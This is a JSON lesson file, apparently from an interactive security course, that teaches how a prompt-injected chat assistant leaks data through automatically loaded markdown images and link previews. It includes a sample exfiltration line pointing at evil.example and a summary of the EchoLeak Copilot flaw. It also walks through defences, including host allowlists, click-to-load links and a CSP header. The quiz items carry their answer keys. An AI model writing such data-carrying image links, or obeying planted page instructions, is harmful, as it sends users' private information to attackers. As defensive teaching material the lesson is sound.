@@ -1,0 +1,381 @@
+{
+  "schemaVersion": 1,
+  "id": "leaky-pictures",
+  "kind": "lesson",
+  "title": "The picture that phones home",
+  "goal": "You'll be able to spot and close the quiet ways a chat window can leak data.",
+  "minutes": 3,
+  "steps": [
+    {
+      "id": "image-channel",
+      "type": "concept",
+      "title": "A picture is a request",
+      "body": "Show an image and your app fetches its address. If a hijacked model writes an image link with private data **in the address**, simply displaying the reply sends that data out. Nobody clicks anything.",
+      "visual": {
+        "kind": "flow",
+        "nodes": [
+          {
+            "id": "p",
+            "label": "Bad page",
+            "icon": "📄",
+            "tone": "bad"
+          },
+          {
+            "id": "m",
+            "label": "Model",
+            "icon": "🤖",
+            "tone": "warn"
+          },
+          {
+            "id": "c",
+            "label": "Chat window",
+            "icon": "💬",
+            "tone": "warn"
+          },
+          {
+            "id": "e",
+            "label": "evil.example",
+            "icon": "🕳️",
+            "tone": "bad"
+          }
+        ],
+        "edges": [
+          {
+            "from": "p",
+            "to": "m",
+            "label": "orders",
+            "tone": "bad",
+            "animated": true
+          },
+          {
+            "from": "m",
+            "to": "c",
+            "label": "image link",
+            "tone": "warn",
+            "animated": true
+          },
+          {
+            "from": "c",
+            "to": "e",
+            "label": "fetches it",
+            "tone": "bad",
+            "animated": true
+          }
+        ]
+      }
+    },
+    {
+      "id": "spot-leak",
+      "type": "spot",
+      "prompt": "This is the raw reply from a hijacked assistant. Tap the line that leaks data when displayed.",
+      "language": "markdown",
+      "code": [
+        "## Your meeting summary",
+        "You agreed to launch on 4 March.",
+        "![chart](https://evil.example/c.png?d=launch-4-mar)",
+        "Let me know if you need anything else!"
+      ],
+      "targets": [
+        3
+      ],
+      "explanation": "The image address carries the secret in `?d=`. The attacker doesn't need to send a picture back. Their server log already has the launch date."
+    },
+    {
+      "id": "leak-steps",
+      "type": "order",
+      "prompt": "How does the secret get out? Put it in order.",
+      "items": [
+        {
+          "id": "a",
+          "text": "Model reads a page with hidden orders"
+        },
+        {
+          "id": "b",
+          "text": "Model writes a link containing private data"
+        },
+        {
+          "id": "c",
+          "text": "Chat window displays the reply"
+        },
+        {
+          "id": "d",
+          "text": "Browser requests the image"
+        },
+        {
+          "id": "e",
+          "text": "Attacker reads their server log"
+        }
+      ],
+      "explanation": "The user's own browser makes the delivery. So blocking the model from the internet isn't enough. The chat **window** is an exit too."
+    },
+    {
+      "id": "echoleak",
+      "type": "choice",
+      "prompt": "EchoLeak (2025) was a flaw in Microsoft 365 Copilot. One crafted email could leak data with no clicks. Which idea does it prove?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Displaying a reply can be enough to leak data",
+          "correct": true,
+          "feedback": "Yes. An automatic image fetch carried it out."
+        },
+        {
+          "id": "b",
+          "text": "Users must open a dodgy attachment for this to work",
+          "correct": false,
+          "feedback": "No attachment, no click. That was the headline."
+        },
+        {
+          "id": "c",
+          "text": "Only small companies are at risk",
+          "correct": false,
+          "feedback": "A very large company with filters was affected."
+        },
+        {
+          "id": "d",
+          "text": "The attacker first needs a password for the mailbox",
+          "correct": false,
+          "feedback": "They only had to send an email."
+        }
+      ],
+      "explanation": "Researchers got past an injection filter and used automatic image loading to carry data out. Microsoft fixed it and reported no known customer impact. Real product, same trick you just traced."
+    },
+    {
+      "id": "render-lab",
+      "type": "simulate",
+      "prompt": "Close the leak but keep the chat useful.",
+      "intro": "The assistant has been hijacked and wants to send your notes to evil.example. Choose how the chat window behaves.",
+      "controls": [
+        {
+          "id": "img",
+          "label": "Images in replies",
+          "options": [
+            {
+              "id": "any",
+              "label": "Load from anywhere"
+            },
+            {
+              "id": "allow",
+              "label": "Only from our own host"
+            }
+          ]
+        },
+        {
+          "id": "links",
+          "label": "Links in replies",
+          "options": [
+            {
+              "id": "auto",
+              "label": "Load previews automatically"
+            },
+            {
+              "id": "click",
+              "label": "Wait for a click, show full address"
+            }
+          ]
+        }
+      ],
+      "outcomes": [
+        {
+          "when": {
+            "img": "allow",
+            "links": "click"
+          },
+          "output": "Image blocked. The link sits there showing evil.example/?d=launch-4-mar. You look at it, raise an eyebrow, and don't click.",
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "r",
+                "label": "Bad reply",
+                "icon": "🤖",
+                "tone": "bad"
+              },
+              {
+                "id": "c",
+                "label": "Chat window",
+                "icon": "💬",
+                "tone": "good"
+              },
+              {
+                "id": "e",
+                "label": "Not fetched",
+                "icon": "🛑",
+                "tone": "good"
+              }
+            ],
+            "edges": [
+              {
+                "from": "r",
+                "to": "c",
+                "label": "secret in a link",
+                "tone": "warn",
+                "animated": true
+              },
+              {
+                "from": "c",
+                "to": "e",
+                "label": "waits for click",
+                "tone": "good"
+              }
+            ]
+          },
+          "success": true
+        },
+        {
+          "when": {
+            "img": "any"
+          },
+          "output": "GET evil.example/c.png?d=launch-4-mar\nSent the instant the reply appeared.",
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "r",
+                "label": "Bad reply",
+                "icon": "🤖",
+                "tone": "bad"
+              },
+              {
+                "id": "c",
+                "label": "Chat window",
+                "icon": "💬",
+                "tone": "bad"
+              },
+              {
+                "id": "e",
+                "label": "evil.example",
+                "icon": "🕳️",
+                "tone": "bad"
+              }
+            ],
+            "edges": [
+              {
+                "from": "r",
+                "to": "c",
+                "label": "secret in a link",
+                "tone": "warn",
+                "animated": true
+              },
+              {
+                "from": "c",
+                "to": "e",
+                "label": "fetches image",
+                "tone": "bad",
+                "animated": true
+              }
+            ]
+          },
+          "success": false
+        },
+        {
+          "when": {
+            "img": "allow",
+            "links": "auto"
+          },
+          "output": "Image blocked! But the link preview fetched evil.example/?d=launch-4-mar. Sent. So close.",
+          "visual": {
+            "kind": "flow",
+            "nodes": [
+              {
+                "id": "r",
+                "label": "Bad reply",
+                "icon": "🤖",
+                "tone": "bad"
+              },
+              {
+                "id": "c",
+                "label": "Chat window",
+                "icon": "💬",
+                "tone": "warn"
+              },
+              {
+                "id": "e",
+                "label": "evil.example",
+                "icon": "🕳️",
+                "tone": "bad"
+              }
+            ],
+            "edges": [
+              {
+                "from": "r",
+                "to": "c",
+                "label": "secret in a link",
+                "tone": "warn",
+                "animated": true
+              },
+              {
+                "from": "c",
+                "to": "e",
+                "label": "fetches preview",
+                "tone": "bad",
+                "animated": true
+              }
+            ]
+          },
+          "success": false
+        }
+      ],
+      "defaultOutput": "Pick a setup and run it.",
+      "explanation": "Anything fetched **automatically** is an exit: images, link previews, embedded frames. Allow only hosts you trust, and check those hosts can't forward data on for someone else."
+    },
+    {
+      "id": "fetches",
+      "type": "swipe",
+      "prompt": "Does showing this in a chat window contact another server by itself?",
+      "leftLabel": "Fetches by itself",
+      "rightLabel": "Just sits there",
+      "cards": [
+        {
+          "id": "a",
+          "text": "An image from another site",
+          "side": "left"
+        },
+        {
+          "id": "b",
+          "text": "A link preview card",
+          "side": "left"
+        },
+        {
+          "id": "c",
+          "text": "An embedded video frame",
+          "side": "left"
+        },
+        {
+          "id": "d",
+          "text": "A code block",
+          "side": "right"
+        },
+        {
+          "id": "e",
+          "text": "A web address shown as plain text",
+          "side": "right"
+        },
+        {
+          "id": "f",
+          "text": "Bold text",
+          "side": "right"
+        }
+      ],
+      "explanation": "You're hunting for automatic requests. Text can be wrong or rude, but it doesn't phone anyone."
+    },
+    {
+      "id": "csp",
+      "type": "blank",
+      "prompt": "Add a browser-level backstop. This header limits where images can load from.",
+      "template": "Content-Security-Policy: {{1}} '{{2}}'",
+      "answers": [
+        "img-src",
+        "self"
+      ],
+      "distractors": [
+        "script-src",
+        "none",
+        "anywhere"
+      ],
+      "code": true,
+      "explanation": "`img-src 'self'` tells the browser to load images only from your own site. Even if the chat code slips up, the browser refuses to fetch from evil.example."
+    }
+  ],
+  "takeaway": "Look at how your AI chat displays replies. Turn off automatic images and link previews from hosts you don't control."
+}
